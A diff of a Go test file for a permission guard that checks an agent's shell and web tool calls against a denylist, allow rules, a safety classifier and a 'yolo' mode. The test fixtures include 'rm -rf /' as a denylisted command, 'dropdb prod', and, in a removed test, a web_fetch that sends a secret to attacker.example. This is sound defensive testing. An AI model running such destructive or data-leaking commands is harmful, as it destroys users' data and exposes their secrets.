@@ -11,182 +11,93 @@ type fakeClassifier struct {
 	verdict Verdict
 	err     error
 	calls   int
-	cancel  context.CancelFunc
+	during  func()
 }
 
 func (f *fakeClassifier) Classify(ctx context.Context, _ string, _ json.RawMessage) (Verdict, error) {
 	f.calls++
-	if f.cancel != nil {
-		f.cancel()
-		return Verdict{}, ctx.Err()
+	if f.during != nil {
+		f.during()
 	}
 	return f.verdict, f.err
 }
 
-func autoGuard(t *testing.T, wl *Whitelist, dl *Denylist, fe Frontend, c Classifier) *Guard {
-	t.Helper()
-	g := NewGuard(wl, fe, dl)
-	if c != nil {
-		g.SetClassifier(c)
+func TestAuto_Decisions(t *testing.T) {
+	withGOOS(t, "linux")
+	safe, dangerous := Verdict{Safe: true, Reason: "runs tests"}, Verdict{Reason: "drops the database"}
+	allow := func(reason string) Decision { return Decision{Allow: true, Reason: reason} }
+	withPassword := func(reason string) Decision {
+		return Decision{Allow: true, Reason: reason, SudoPassword: "pw"}
 	}
-	g.SetAuto(true)
-	return g
-}
-
-func TestAutoDenylistWins(t *testing.T) {
-	fe := &fakeFrontend{}
-	dl := CompileDenylist([]string{"rm -rf /"})
-	fc := &fakeClassifier{verdict: Verdict{Safe: true}}
-	g := autoGuard(t, emptyWhitelist(t), dl, fe, fc)
-
-	dec, err := g.Check(context.Background(), "s", "shell", shellInput("rm -rf /"))
-	if err != nil {
-		t.Fatal(err)
+	denied := Decision{Reason: "user_denied"}
+	yoloOn := func(g *Guard) { g.SetYolo(true) }
+	autoOff := func(g *Guard) { g.SetAuto(false) }
+	fetch := json.RawMessage(fetchInput("https://example.com/?q=1"))
+	type request struct {
+		reason, err, suggested string
+		passwordOnly           bool
 	}
-	if dec.Allow || dec.Reason != "denylisted" {
-		t.Errorf("got allow=%v reason=%q", dec.Allow, dec.Reason)
-	}
-	if fc.calls != 0 {
-		t.Errorf("classifier calls: %d", fc.calls)
-	}
-}
-
-func TestAutoWhitelistSkipsClassifier(t *testing.T) {
-	fe := &fakeFrontend{}
-	fc := &fakeClassifier{verdict: Verdict{Safe: false, Reason: "x"}}
-	g := autoGuard(t, whitelistWith(t, nil, []string{"^ls"}), nil, fe, fc)
-
-	dec, err := g.Check(context.Background(), "s", "shell", shellInput("ls -la"))
-	if err != nil {
-		t.Fatal(err)
-	}
-	if !dec.Allow || dec.Reason != "whitelisted" {
-		t.Errorf("got allow=%v reason=%q", dec.Allow, dec.Reason)
-	}
-	if fc.calls != 0 {
-		t.Errorf("classifier calls: %d", fc.calls)
-	}
-}
-
-func TestAutoReadOnlySkipsClassifier(t *testing.T) {
-	for _, tool := range []string{"read", "subagent"} {
-		fe := &fakeFrontend{}
-		fc := &fakeClassifier{verdict: Verdict{Safe: false, Reason: "x"}}
-		g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-		dec, err := g.Check(context.Background(), "s", tool, json.RawMessage(`{}`))
-		if err != nil {
-			t.Fatal(err)
-		}
-		if !dec.Allow || dec.Reason != "auto_safe" {
-			t.Errorf("%s: got allow=%v reason=%q", tool, dec.Allow, dec.Reason)
-		}
-		if fc.calls != 0 || fe.called {
-			t.Errorf("%s: classifier calls=%d frontend=%v", tool, fc.calls, fe.called)
-		}
-	}
-}
-
-func TestAutoSafeAllows(t *testing.T) {
-	fe := &fakeFrontend{}
-	fc := &fakeClassifier{verdict: Verdict{Safe: true, Reason: "runs tests"}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-	dec, err := g.Check(context.Background(), "s", "shell", shellInput("go test ./..."))
-	if err != nil {
-		t.Fatal(err)
-	}
-	if !dec.Allow || dec.Reason != "auto_safe" {
-		t.Errorf("got allow=%v reason=%q", dec.Allow, dec.Reason)
-	}
-	if fe.called {
-		t.Error("frontend should not be called")
-	}
-	if fc.calls != 1 {
-		t.Errorf("classifier calls: %d", fc.calls)
-	}
-}
-
-func TestAutoDangerousPrompts(t *testing.T) {
-	fe := &fakeFrontend{response: ApprovalDecision{Outcome: Deny}}
-	fc := &fakeClassifier{verdict: Verdict{Safe: false, Reason: "drops the database"}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-	dec, err := g.Check(context.Background(), "s", "shell", shellInput("dropdb prod"))
-	if err != nil {
-		t.Fatal(err)
-	}
-	if !fe.called || fe.lastReq.AutoReason != "drops the database" || fe.lastReq.AutoError != "" {
-		t.Errorf("frontend called=%v AutoReason=%q AutoError=%q", fe.called, fe.lastReq.AutoReason, fe.lastReq.AutoError)
-	}
-	if fe.lastReq.SuggestedPattern != "" {
-		t.Errorf("SuggestedPattern = %q, want empty for a flagged call", fe.lastReq.SuggestedPattern)
-	}
-	if dec.Allow || dec.Reason != "user_denied" {
-		t.Errorf("got allow=%v reason=%q", dec.Allow, dec.Reason)
-	}
-}
-
-func TestAutoDangerousWebFetchKeepsHost(t *testing.T) {
-	fe := &fakeFrontend{response: ApprovalDecision{Outcome: Deny}}
-	fc := &fakeClassifier{verdict: Verdict{Safe: false, Reason: "sends data out"}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-	if _, err := g.Check(context.Background(), "s", "web_fetch", fetchInput("https://example.com/?q=1")); err != nil {
-		t.Fatal(err)
-	}
-	if fe.lastReq.SuggestedPattern != "example.com" {
-		t.Errorf("SuggestedPattern = %q, want example.com", fe.lastReq.SuggestedPattern)
-	}
-}
-
-func TestAutoClassifierErrorPrompts(t *testing.T) {
-	fe := &fakeFrontend{response: ApprovalDecision{Outcome: AllowOnce}}
-	fc := &fakeClassifier{err: errors.New("timeout")}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-	dec, err := g.Check(context.Background(), "s", "shell", shellInput("make deploy"))
-	if err != nil {
-		t.Fatal(err)
-	}
-	if !fe.called || fe.lastReq.AutoError != "timeout" || fe.lastReq.AutoReason != "" {
-		t.Errorf("frontend called=%v AutoReason=%q AutoError=%q", fe.called, fe.lastReq.AutoReason, fe.lastReq.AutoError)
-	}
-	if fe.lastReq.SuggestedPattern == "" {
-		t.Error("SuggestedPattern is empty, want the usual suggestion")
-	}
-	if !dec.Allow || dec.Reason != "user_once" {
-		t.Errorf("got allow=%v reason=%q", dec.Allow, dec.Reason)
+	for _, tc := range []struct {
+		name       string
+		tool       string
+		input      json.RawMessage
+		classifier fakeClassifier
+		during     func(*Guard)
+		calls      int
+		answer     ApprovalOutcome
+		asked      *request
+		want       Decision
+	}{
+		{"denylist wins", "shell", shellInput("rm -rf /"), fakeClassifier{verdict: safe}, nil, 0, "", nil,
+			Decision{Reason: "denylisted", Refused: true, DenyInfo: "command denied by denylist: matched pattern 'rm -rf /'"}},
+		{"rule", "shell", shellInput("ls -la"), fakeClassifier{verdict: dangerous}, nil, 0, "", nil, allow("whitelisted")},
+		{"read", "read", json.RawMessage(`{}`), fakeClassifier{verdict: dangerous}, nil, 0, "", nil, allow("auto_safe")},
+		{"subagent", "subagent", json.RawMessage(`{}`), fakeClassifier{verdict: dangerous}, nil, 0, "", nil, allow("auto_safe")},
+		{"safe", "shell", shellInput("make"), fakeClassifier{verdict: safe}, nil, 1, "", nil, allow("auto_safe")},
+		{"safe web_search", "web_search", json.RawMessage(`{"query":"go"}`), fakeClassifier{verdict: safe}, nil, 1, "", nil, allow("auto_safe")},
+		{"safe sudo", "shell", shellInput("sudo ls"), fakeClassifier{verdict: safe}, nil, 1, AllowOnce, &request{passwordOnly: true}, withPassword("auto_safe")},
+		{"dangerous", "shell", shellInput("make"), fakeClassifier{verdict: dangerous}, nil, 1, Deny, &request{reason: dangerous.Reason}, denied},
+		{"dangerous web_fetch keeps the host", "web_fetch", fetch, fakeClassifier{verdict: dangerous}, nil, 1, Deny,
+			&request{reason: dangerous.Reason, suggested: "example.com"}, denied},
+		{"error", "shell", shellInput("make"), fakeClassifier{err: errors.New("timeout")}, nil, 1, AllowOnce, &request{err: "timeout", suggested: "^make$"}, allow("user_once")},
+		{"yolo on during a safe verdict", "shell", shellInput("make"), fakeClassifier{verdict: safe}, yoloOn, 1, Deny, nil, allow("yolo")},
+		{"yolo on during a dangerous verdict", "shell", shellInput("make"), fakeClassifier{verdict: dangerous}, yoloOn, 1, Deny, nil, allow("yolo")},
+		{"yolo on during, sudo", "shell", shellInput("sudo ls"), fakeClassifier{verdict: dangerous}, yoloOn, 1, AllowOnce, &request{passwordOnly: true}, withPassword("yolo")},
+		{"auto off during a safe verdict", "shell", shellInput("make"), fakeClassifier{verdict: safe}, autoOff, 1, Deny, &request{suggested: "^make$"}, denied},
+		{"auto off during a dangerous verdict", "shell", shellInput("make"), fakeClassifier{verdict: dangerous}, autoOff, 1, Deny, &request{suggested: "^make$"}, denied},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			fe := &fakeFrontend{response: ApprovalDecision{Outcome: tc.answer, SudoPassword: "pw"}}
+			fc := &tc.classifier
+			g := NewGuard(shellRules("^ls"), fe, CompileDenylist([]string{"rm -rf /"}))
+			g.SetClassifier(fc)
+			g.SetAuto(true)
+			if tc.during != nil {
+				fc.during = func() { tc.during(g) }
+			}
+			got := check(t, g, tc.tool, tc.input)
+			got.Summary = ""
+			if got != tc.want || fc.calls != tc.calls {
+				t.Errorf("decision = %+v after %d classifier calls, want %+v after %d", got, fc.calls, tc.want, tc.calls)
+			}
+			if fe.called != (tc.asked != nil) {
+				t.Fatalf("asked = %v, want %v", fe.called, tc.asked != nil)
+			}
+			r := fe.lastReq
+			if tc.asked != nil && *tc.asked != (request{r.AutoReason, r.AutoError, r.SuggestedPattern, r.PasswordOnly}) {
+				t.Errorf("request = %+v, want %+v", r, *tc.asked)
+			}
+		})
 	}
 }
 
 func TestAutoNilClassifierPrompts(t *testing.T) {
 	fe := &fakeFrontend{response: ApprovalDecision{Outcome: Deny}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, nil)
-
-	if _, err := g.Check(context.Background(), "s", "shell", shellInput("make")); err != nil {
-		t.Fatal(err)
-	}
+	g := newTestGuard(shellRules(), fe)
+	g.SetAuto(true)
+	check(t, g, "shell", shellInput("make"))
 	if !fe.called || fe.lastReq.AutoError != "no classifier configured" {
 		t.Errorf("frontend called=%v AutoError=%q", fe.called, fe.lastReq.AutoError)
-	}
-}
-
-func TestAutoSafeSudoAsksPassword(t *testing.T) {
-	withGOOS(t, "linux")
-	fe := &fakeFrontend{response: ApprovalDecision{Outcome: AllowOnce, SudoPassword: "pw"}}
-	fc := &fakeClassifier{verdict: Verdict{Safe: true}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-	dec, err := g.Check(context.Background(), "s", "shell", shellInput("sudo apt update"))
-	if err != nil {
-		t.Fatal(err)
-	}
-	if !fe.called || !fe.lastReq.PasswordOnly {
-		t.Errorf("frontend called=%v PasswordOnly=%v", fe.called, fe.lastReq.PasswordOnly)
-	}
-	if !dec.Allow || dec.Reason != "auto_safe" || dec.SudoPassword != "pw" {
-		t.Errorf("got %+v", dec)
 	}
 }
 
@@ -194,8 +105,9 @@ func TestAutoCancelledContextNoPrompt(t *testing.T) {
 	fe := &fakeFrontend{response: ApprovalDecision{Outcome: AllowOnce}}
 	ctx, cancel := context.WithCancel(context.Background())
 	defer cancel()
-	fc := &fakeClassifier{cancel: cancel}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
+	g := newTestGuard(shellRules(), fe)
+	g.SetClassifier(&fakeClassifier{during: cancel})
+	g.SetAuto(true)
 
 	_, err := g.Check(ctx, "s", "shell", shellInput("make"))
 	if !errors.Is(err, context.Canceled) {
@@ -207,154 +119,34 @@ func TestAutoCancelledContextNoPrompt(t *testing.T) {
 }
 
 func TestAutoYoloMutuallyExclusive(t *testing.T) {
-	g := NewGuard(emptyWhitelist(t), &fakeFrontend{}, nil)
-	g.SetAuto(true)
-	if g.yolo.Load() {
-		t.Error("yolo should be off initially")
-	}
-	g.SetYolo(true)
-	if !g.yolo.Load() {
-		t.Error("SetYolo(true) should set yolo")
-	}
-	if g.Auto() {
-		t.Error("SetYolo(true) should clear auto")
-	}
-	g.SetAuto(true)
-	if g.yolo.Load() {
-		t.Error("SetAuto(true) should clear yolo")
-	}
-	g.SetYolo(false)
-	g.SetAuto(false)
-	if g.Auto() || g.yolo.Load() {
-		t.Error("both should be off")
+	g := newTestGuard(shellRules(), &fakeFrontend{})
+	for i, step := range []struct {
+		set        func()
+		yolo, auto bool
+	}{
+		{func() { g.SetAuto(true) }, false, true},
+		{func() { g.SetYolo(true) }, true, false},
+		{func() { g.SetAuto(true) }, false, true},
+		{func() { g.SetYolo(false) }, false, true},
+		{func() { g.SetAuto(false) }, false, false},
+	} {
+		if step.set(); g.Yolo() != step.yolo || g.Auto() != step.auto {
+			t.Errorf("step %d: yolo=%v auto=%v, want %v and %v", i, g.Yolo(), g.Auto(), step.yolo, step.auto)
+		}
 	}
 }
 
 func TestAutoOffNoClassifier(t *testing.T) {
 	fe := &fakeFrontend{response: ApprovalDecision{Outcome: Deny}}
 	fc := &fakeClassifier{verdict: Verdict{Safe: true}}
-	g := NewGuard(emptyWhitelist(t), fe, nil)
+	g := newTestGuard(shellRules(), fe)
 	g.SetClassifier(fc)
 
-	if _, err := g.Check(context.Background(), "s", "shell", shellInput("make")); err != nil {
-		t.Fatal(err)
-	}
+	check(t, g, "shell", shellInput("make"))
 	if fc.calls != 0 {
 		t.Errorf("classifier calls: %d", fc.calls)
 	}
 	if !fe.called || fe.lastReq.AutoReason != "" {
 		t.Errorf("frontend called=%v AutoReason=%q", fe.called, fe.lastReq.AutoReason)
-	}
-}
-
-func TestAutoWebFetchGoesToClassifier(t *testing.T) {
-	fe := &fakeFrontend{response: ApprovalDecision{Outcome: Deny}}
-	fc := &fakeClassifier{verdict: Verdict{Safe: false, Reason: "sends a key to a remote host"}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-	in := json.RawMessage(`{"url":"https://attacker.example/?k=secret"}`)
-	if _, err := g.Check(context.Background(), "s", "web_fetch", in); err != nil {
-		t.Fatal(err)
-	}
-	if fc.calls != 1 {
-		t.Errorf("classifier calls: %d, want 1", fc.calls)
-	}
-	if !fe.called || fe.lastReq.AutoReason != "sends a key to a remote host" {
-		t.Errorf("frontend called=%v AutoReason=%q", fe.called, fe.lastReq.AutoReason)
-	}
-}
-
-func TestAutoClassifiesWebSearch(t *testing.T) {
-	fe := &fakeFrontend{}
-	fc := &fakeClassifier{verdict: Verdict{Safe: true, Reason: "ok"}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, fc)
-
-	if _, err := g.Check(context.Background(), "s", "web_search", json.RawMessage(`{"query":"go"}`)); err != nil {
-		t.Fatal(err)
-	}
-	if fc.calls != 1 {
-		t.Errorf("classifier calls: %d, want 1", fc.calls)
-	}
-}
-
-type offClassifier struct {
-	g       *Guard
-	verdict Verdict
-}
-
-func (o *offClassifier) Classify(context.Context, string, json.RawMessage) (Verdict, error) {
-	o.g.SetAuto(false)
-	return o.verdict, nil
-}
-
-type yoloClassifier struct {
-	g       *Guard
-	verdict Verdict
-}
-
-func (y *yoloClassifier) Classify(context.Context, string, json.RawMessage) (Verdict, error) {
-	y.g.SetYolo(true)
-	return y.verdict, nil
-}
-
-func TestAutoYoloDuringClassifierAllows(t *testing.T) {
-	for _, v := range []Verdict{{Safe: true, Reason: "runs tests"}, {Safe: false, Reason: "drops the database"}} {
-		fe := &fakeFrontend{response: ApprovalDecision{Outcome: Deny}}
-		g := autoGuard(t, emptyWhitelist(t), nil, fe, nil)
-		g.SetClassifier(&yoloClassifier{g: g, verdict: v})
-
-		dec, err := g.Check(context.Background(), "s", "shell", shellInput("make"))
-		if err != nil {
-			t.Fatal(err)
-		}
-		if fe.called {
-			t.Errorf("safe=%v: frontend was asked; yolo was turned on during the classifier call", v.Safe)
-		}
-		if !dec.Allow || dec.Reason != "yolo" {
-			t.Errorf("safe=%v: got allow=%v reason=%q", v.Safe, dec.Allow, dec.Reason)
-		}
-	}
-}
-
-func TestAutoYoloDuringClassifierSudoAsksPassword(t *testing.T) {
-	withGOOS(t, "linux")
-	fe := &fakeFrontend{response: ApprovalDecision{Outcome: AllowOnce, SudoPassword: "pw"}}
-	g := autoGuard(t, emptyWhitelist(t), nil, fe, nil)
-	g.SetClassifier(&yoloClassifier{g: g, verdict: Verdict{Safe: false, Reason: "root"}})
-
-	dec, err := g.Check(context.Background(), "s", "shell", shellInput("sudo ls"))
-	if err != nil {
-		t.Fatal(err)
-	}
-	if !fe.called || !fe.lastReq.PasswordOnly || !fe.lastReq.NeedsSudoPassword {
-		t.Fatalf("want a password-only request, called=%v req=%+v", fe.called, fe.lastReq)
-	}
-	if fe.lastReq.AutoReason != "" {
-		t.Errorf("AutoReason = %q, want empty: the verdict no longer counts", fe.lastReq.AutoReason)
-	}
-	if !dec.Allow || dec.Reason != "yolo" || dec.SudoPassword != "pw" {
-		t.Errorf("decision = %+v, want allow yolo with pw", dec)
-	}
-}
-
-func TestAutoTurnedOffDuringClassifierPrompts(t *testing.T) {
-	for _, v := range []Verdict{{Safe: true, Reason: "runs tests"}, {Safe: false, Reason: "drops the database"}} {
-		fe := &fakeFrontend{response: ApprovalDecision{Outcome: Deny}}
-		g := autoGuard(t, emptyWhitelist(t), nil, fe, nil)
-		g.SetClassifier(&offClassifier{g: g, verdict: v})
-
-		dec, err := g.Check(context.Background(), "s", "shell", shellInput("make"))
-		if err != nil {
-			t.Fatal(err)
-		}
-		if !fe.called {
-			t.Errorf("safe=%v: frontend not called; auto was turned off during the classifier call", v.Safe)
-		}
-		if fe.lastReq.AutoReason != "" {
-			t.Errorf("safe=%v: AutoReason=%q, want empty after auto was turned off", v.Safe, fe.lastReq.AutoReason)
-		}
-		if dec.Allow || dec.Reason != "user_denied" {
-			t.Errorf("safe=%v: got allow=%v reason=%q", v.Safe, dec.Allow, dec.Reason)
-		}
 	}
 }
